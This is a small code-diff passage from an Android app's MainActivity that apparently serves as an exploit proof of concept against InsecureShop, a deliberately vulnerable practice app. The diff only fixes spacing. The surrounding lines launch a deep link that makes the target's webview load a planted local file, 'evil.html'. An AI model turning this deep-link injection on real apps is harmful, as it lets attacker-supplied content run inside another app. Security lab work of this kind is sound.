@@ -134,7 +134,7 @@ public class MainActivity extends AppCompatActivity {
         });
 
         Button button = findViewById(R.id.button);
-        button .setOnClickListener(v -> {
+        button.setOnClickListener(v -> {
             Intent view = new Intent(Intent.ACTION_VIEW,
                     Uri.parse("insecureshop://com.insecureshop/web?url=file:///data/local/tmp/evil.html"));
             view.addCategory(Intent.CATEGORY_BROWSABLE);
